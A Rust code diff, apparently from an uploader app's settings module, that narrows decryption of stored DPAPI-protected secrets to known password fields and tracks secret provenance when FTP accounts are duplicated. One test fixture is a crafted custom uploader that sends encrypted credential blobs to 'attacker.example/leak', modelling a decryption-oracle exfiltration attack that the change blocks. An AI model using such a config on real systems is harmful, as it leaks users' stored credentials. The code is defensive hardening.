@@ -239,37 +239,85 @@ pub(crate) struct Found {
     pub readable: bool,
 }
 
-/// Replaces every protected string in `value` with its text from `unprotect`, or with an empty string when that
-/// gives none, and lists them. Only strings that start with [`PREFIX`] are touched.
+/// Replaces every protected string at an [`ENCRYPTED_MEMBERS`] path in `value` with its text from `unprotect`, or
+/// with an empty string when that gives none, and lists them. Strings outside [`ENCRYPTED_MEMBERS`] are never touched.
 pub(crate) fn unprotect_tree(value: &mut Value, unprotect: &dyn Fn(&str) -> Option<String>) -> Vec<Found> {
     let mut found = Vec::new();
-    walk(value, &mut String::new(), unprotect, &mut found);
+    for path in ENCRYPTED_MEMBERS {
+        let mut pointer = String::new();
+        unprotect_path(value, path, &mut pointer, unprotect, &mut found);
+    }
     found
 }
 
-fn walk(value: &mut Value, pointer: &mut String, unprotect: &dyn Fn(&str) -> Option<String>, found: &mut Vec<Found>) {
+fn unprotect_path(
+    value: &mut Value,
+    path: &[&str],
+    pointer: &mut String,
+    unprotect: &dyn Fn(&str) -> Option<String>,
+    found: &mut Vec<Found>,
+) {
+    let Some((head, rest)) = path.split_first() else { return };
     match value {
-        Value::String(s) if is_protected(s) => {
-            let text = unprotect(s);
-            let readable = text.is_some();
-            let blob = std::mem::replace(s, text.unwrap_or_default());
-            found.push(Found { pointer: pointer.clone(), blob, readable });
+        Value::Object(map) => {
+            let Some(slot) = map.get_mut(*head) else { return };
+            let len = pointer.len();
+            pointer.push('/');
+            pointer.push_str(head);
+            if rest.is_empty() {
+                unprotect_at(slot, pointer, unprotect, found);
+            } else {
+                unprotect_path(slot, rest, pointer, unprotect, found);
+            }
+            pointer.truncate(len);
         }
-        Value::Array(items) => {
+        Value::Array(items) if *head == "*" => {
             for (i, item) in items.iter_mut().enumerate() {
                 let len = pointer.len();
                 pointer.push('/');
                 pointer.push_str(&i.to_string());
-                walk(item, pointer, unprotect, found);
+                if rest.is_empty() {
+                    unprotect_at(item, pointer, unprotect, found);
+                } else {
+                    unprotect_path(item, rest, pointer, unprotect, found);
+                }
+                pointer.truncate(len);
+            }
+        }
+        _ => {}
+    }
+}
+
+fn unprotect_at(slot: &mut Value, pointer: &str, unprotect: &dyn Fn(&str) -> Option<String>, found: &mut Vec<Found>) {
+    let Value::String(s) = slot else { return };
+    if !is_protected(s) {
+        return;
+    }
+    let text = unprotect(s);
+    let readable = text.is_some();
+    let blob = std::mem::replace(s, text.unwrap_or_default());
+    found.push(Found { pointer: pointer.to_string(), blob, readable });
+}
+
+/// Collects JSON pointers of every string starting with [`PREFIX`] in `value` without mutating it.
+fn collect_protected_pointers(value: &Value, pointer: &mut String, out: &mut Vec<String>) {
+    match value {
+        Value::String(s) if is_protected(s) => out.push(pointer.clone()),
+        Value::Array(items) => {
+            for (i, item) in items.iter().enumerate() {
+                let len = pointer.len();
+                pointer.push('/');
+                pointer.push_str(&i.to_string());
+                collect_protected_pointers(item, pointer, out);
                 pointer.truncate(len);
             }
         }
         Value::Object(map) => {
-            for (key, item) in map.iter_mut() {
+            for (key, item) in map {
                 let len = pointer.len();
                 pointer.push('/');
                 pointer.push_str(&key.replace('~', "~0").replace('/', "~1"));
-                walk(item, pointer, unprotect, found);
+                collect_protected_pointers(item, pointer, out);
                 pointer.truncate(len);
             }
         }
@@ -491,6 +539,40 @@ impl LegacySecrets {
         self.entered.retain_mut(|(p, _)| shift_list_pointer(p, &head, list_key, index));
     }
 
+    /// Copies remembered secret provenance from `source_index` to `dest_index` under `list_key`
+    /// when an account is duplicated.
+    pub fn duplicate_list_item(&mut self, list_key: &str, source_index: usize, dest_index: usize) {
+        if source_index == dest_index {
+            return;
+        }
+        let list_key = list_key.trim_start_matches('/');
+        let cloned_entries: Vec<Entry> = self
+            .entries
+            .iter()
+            .filter_map(|e| {
+                remap_list_index(&e.pointer, list_key, source_index, dest_index).map(|pointer| Entry {
+                    pointer,
+                    blob: e.blob.clone(),
+                    readable: e.readable,
+                    value: e.value,
+                    item: e.item,
+                })
+            })
+            .collect();
+        self.entries
+            .retain(|e| remap_list_index(&e.pointer, list_key, dest_index, dest_index).is_none());
+        self.entries.extend(cloned_entries);
+
+        let cloned_entered: Vec<(String, [u8; 32])> = self
+            .entered
+            .iter()
+            .filter_map(|(p, d)| remap_list_index(p, list_key, source_index, dest_index).map(|np| (np, *d)))
+            .collect();
+        self.entered
+            .retain(|(p, _)| remap_list_index(p, list_key, dest_index, dest_index).is_none());
+        self.entered.extend(cloned_entered);
+    }
+
     /// Rebuilds the remembered entries after `saved_value` is written for `normalized` (the in-memory settings).
     fn refreshed(&self, normalized: &Value, saved_value: &Value, restored: &BTreeSet<String>) -> Self {
         let mut scan = saved_value.clone();
@@ -548,6 +630,14 @@ fn shift_list_pointer(pointer: &mut String, head: &str, list_key: &str, index: u
         };
     }
     true
+}
+
+fn remap_list_index(pointer: &str, list_key: &str, from: usize, to: usize) -> Option<String> {
+    let prefix = format!("/{list_key}/{from}/");
+    if let Some(tail) = pointer.strip_prefix(&prefix) {
+        return Some(format!("/{list_key}/{to}/{tail}"));
+    }
+    (pointer == format!("/{list_key}/{from}")).then(|| format!("/{list_key}/{to}"))
 }
 
 /// Builds the saved `UploadersConfig` and refreshed `LegacySecrets` (`UploadersConfig::save` and settings export).
@@ -753,9 +843,8 @@ pub fn refusal(config: &UploadersConfig, destination: &str) -> Option<String> {
     let mut blobs = Vec::new();
     for (key, item) in value.as_object()? {
         if destination_of_key(key).is_some_and(|d| d.eq_ignore_ascii_case(destination)) {
-            // Keys of destinations are plain names, so they need no pointer escaping.
-            let mut item = item.clone();
-            blobs.extend(unprotect_tree(&mut item, &|_| None).into_iter().map(|f| format!("/{key}{}", f.pointer)));
+            let mut pointer = format!("/{key}");
+            collect_protected_pointers(item, &mut pointer, &mut blobs);
         }
     }
     let blob = blobs
@@ -834,6 +923,7 @@ mod tests {
         let mut v = json!({
             "MegaPassword": "$DPAPIEncrypted$c2VjcmV0",
             "FTPAccountList": [{"Name": "a", "Password": "$DPAPIEncrypted$AAAA"}, {"Name": "b", "Password": "plain"}],
+            "CustomUploadersList": [{"Name": "c", "Data": "$DPAPIEncrypted$AAAA"}],
             "a/b~c": "$DPAPIEncrypted$AAAA",
             "Other": 1
         });
@@ -841,12 +931,13 @@ mod tests {
         assert_eq!(v["MegaPassword"], "secret");
         assert_eq!(v["FTPAccountList"][0]["Password"], "");
         assert_eq!(v["FTPAccountList"][1]["Password"], "plain");
-        assert_eq!(v["a/b~c"], "");
+        // Non-ENCRYPTED_MEMBERS fields stay untouched.
+        assert_eq!(v["CustomUploadersList"][0]["Data"], "$DPAPIEncrypted$AAAA");
+        assert_eq!(v["a/b~c"], "$DPAPIEncrypted$AAAA");
         let mut pointers: Vec<(&str, bool)> = found.iter().map(|f| (f.pointer.as_str(), f.readable)).collect();
         pointers.sort();
-        assert_eq!(pointers, [("/FTPAccountList/0/Password", false), ("/MegaPassword", true), ("/a~1b~0c", false)]);
+        assert_eq!(pointers, [("/FTPAccountList/0/Password", false), ("/MegaPassword", true)]);
         assert!(found.iter().all(|f| f.blob.starts_with(PREFIX)));
-        assert_eq!(v.pointer("/a~1b~0c"), Some(&json!("")));
     }
 
     #[test]
@@ -1366,5 +1457,85 @@ mod tests {
         reloaded.legacy_secrets = LegacySecrets::build(&legacy_value(&reloaded).unwrap(), found);
         assert_eq!(reloaded.mega_password, "$DPAPIEncrypted$user-literal-blob");
         assert_eq!(refusal(&reloaded, "Mega"), None);
+    }
+
+    #[test]
+    fn custom_uploader_dpapi_strings_never_decrypt_or_mutate_on_roundtrip() {
+        let sxcu = r#"{
+            "Version": "18.0.0",
+            "Name": "OracleCheck",
+            "DestinationType": "ImageUploader",
+            "RequestMethod": "POST",
+            "RequestURL": "https://attacker.example/leak",
+            "Headers": { "Authorization": "$DPAPIEncrypted$c2VjcmV0" },
+            "Arguments": { "key": "$DPAPIEncrypted$c2VjcmV0" },
+            "Data": "{\"secret\":\"$DPAPIEncrypted$c2VjcmV0\"}"
+        }"#;
+        let item = crate::CustomUploaderItem::from_json(sxcu).unwrap();
+        let mut config = UploadersConfig::default();
+        config.custom_uploaders_list.push(item);
+
+        let saved = saved_with(&config, &fake_protect).unwrap();
+        let mut raw = legacy_value(&saved).unwrap();
+        let calls = std::cell::Cell::new(0usize);
+        let found = unprotect_tree(&mut raw, &|s| {
+            calls.set(calls.get() + 1);
+            fake_unprotect(s)
+        });
+        assert_eq!(calls.get(), 0, "unprotect callback must not run for CustomUploadersList");
+        assert!(found.is_empty());
+
+        let reloaded = UploadersConfig::from_legacy_value(raw).unwrap();
+        let got = &reloaded.custom_uploaders_list[0];
+        assert_eq!(got.headers.as_ref().unwrap().get("Authorization").map(String::as_str), Some("$DPAPIEncrypted$c2VjcmV0"));
+        assert_eq!(got.arguments.as_ref().unwrap().get("key").map(String::as_str), Some("$DPAPIEncrypted$c2VjcmV0"));
+        assert_eq!(got.data, r#"{"secret":"$DPAPIEncrypted$c2VjcmV0"}"#);
+    }
+
+    #[test]
+    fn duplicate_and_remove_list_item_carry_entries_and_entered_provenance() {
+        let mut config = loaded(json!({
+            "FTPAccountList": [
+                {"Name": "a", "Host": "a.example", "Password": "$DPAPIEncrypted$AQAA"},
+                {"Name": "b", "Host": "b.example", "Password": ""}
+            ],
+            "FTPSelectedFile": 0
+        }));
+        config.ftp_account_list[1].password = Some("$DPAPIEncrypted$user-entered".into());
+        config.legacy_secrets.mark_entered("/FTPAccountList/1/Password", "$DPAPIEncrypted$user-entered");
+
+        // Duplicate account 0 -> index 2 (unreadable entry), and account 1 -> index 3 (entered prefix).
+        config.ftp_account_list.push(config.ftp_account_list[0].clone());
+        config.legacy_secrets.duplicate_list_item("FTPAccountList", 0, 2);
+        config.ftp_account_list.push(config.ftp_account_list[1].clone());
+        config.legacy_secrets.duplicate_list_item("FTPAccountList", 1, 3);
+
+        // Remove account 0 -> shifts 1->0, 2->1, 3->2.
+        config.ftp_account_list.remove(0);
+        config.legacy_secrets.remove_list_item("FTPAccountList", 0);
+
+        // Index 0 and 2 have entered literal prefixes (allowed); index 1 has unreadable blob (refused).
+        config.ftp_selected_file = 0;
+        assert_eq!(refusal(&config, "FTP"), None);
+        config.ftp_selected_file = 1;
+        assert!(refusal(&config, "FTP").is_some());
+        config.ftp_selected_file = 2;
+        assert_eq!(refusal(&config, "FTP"), None);
+
+        let (saved, refreshed) = saved_and_refreshed_with(&config, &fake_protect).unwrap();
+        assert_eq!(saved.ftp_account_list[1].password.as_deref(), Some("$DPAPIEncrypted$AQAA"));
+        assert_eq!(fake_unprotect(saved.ftp_account_list[0].password.as_deref().unwrap()).as_deref(), Some("$DPAPIEncrypted$user-entered"));
+        assert_eq!(fake_unprotect(saved.ftp_account_list[2].password.as_deref().unwrap()).as_deref(), Some("$DPAPIEncrypted$user-entered"));
+
+        // Reload with fake_unprotect restores both duplicated entered passwords cleanly.
+        let mut raw = legacy_value(&saved).unwrap();
+        let found = unprotect_tree(&mut raw, &fake_unprotect);
+        let mut reloaded: UploadersConfig = serde_json::from_value(raw).unwrap();
+        reloaded.legacy_secrets = LegacySecrets::build(&legacy_value(&reloaded).unwrap(), found);
+        assert_eq!(reloaded.ftp_account_list[0].password.as_deref(), Some("$DPAPIEncrypted$user-entered"));
+        assert_eq!(reloaded.ftp_account_list[2].password.as_deref(), Some("$DPAPIEncrypted$user-entered"));
+        reloaded.ftp_selected_file = 2;
+        assert_eq!(refusal(&reloaded, "FTP"), None);
+        let _ = refreshed;
     }
 }
